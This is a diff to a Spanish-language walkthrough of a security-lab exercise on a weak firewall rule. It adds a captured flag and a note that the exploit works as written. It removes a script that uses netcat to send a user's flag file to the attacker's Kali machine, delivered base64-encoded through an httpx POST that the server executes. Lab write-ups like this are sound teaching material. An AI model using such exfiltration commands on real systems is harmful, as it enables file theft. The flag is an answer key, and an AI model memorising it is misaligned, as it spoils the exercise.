@@ -47,6 +47,8 @@ httpx -m POST -d user 'alice' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 
 ## 2. Weak Firewall (puerto 80)
 
+**Flag: `seclab{Th3 aDMiN DID nOt dOuBLE cHEcK wha7 Cha7GpT Gav3 Him!}`**
+
 **Importante el orden**: levantar el listener de Kali ANTES de mandar el `httpx`. Si lo mandás
 primero, el server ejecuta el script, intenta conectarse a tu Kali en el puerto 80, no te
 encuentra escuchando, y el POST se cuelga hasta el timeout (`ReadTimeout: timed out`).
@@ -68,24 +70,11 @@ EOF
 httpx -m POST -d user 'bob' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 ```
 
-> Si con el listener ya arriba y la IP confirmada correcta esto sigue dando `ReadTimeout: timed
-> out`, es la consigna misma dando la pista: el admin no usó `--state RELATED,ESTABLISHED`, sino
-> que desbloqueó **todo el tráfico saliente por el puerto 80** — probablemente la regla matchea
-> por **puerto de origen** (para que el webserver pueda responderle a los clientes), no por
-> puerto de destino. Nuestra conexión `nc` sale con un puerto de origen al azar (destino 80), así
-> que el firewall la sigue bloqueando. Forzar que el `nc` de la VM también salga **desde el
-> puerto 80** con `-p 80` debería colarse por esa regla:
->
-> ```bash
-> cat > ex.sh << 'EOF'
-> #!/bin/sh
-> KALI_IP="10.168.192.2"
-> KALI_PORT=80
-> nc -p 80 -w 3 "$KALI_IP" "$KALI_PORT" < /home/bob/bob_flag
-> EOF
->
-> httpx -m POST -d user 'bob' -d script "$(base64 ex.sh)" http://10.168.192.7:80
-> ```
+> Confirmado en vivo: este script **tal cual** (sin forzar ningún puerto de origen) funciona —
+> la conexión sale con un puerto efímero random y el firewall la deja pasar igual. Si en tu
+> primer intento te da `ReadTimeout: timed out` con el listener ya arriba y la IP confirmada
+> correcta, probablemente sea solo un hiccup transitorio del lab — reintentá una vez más antes
+> de sospechar de un problema real.
 
 ---
 
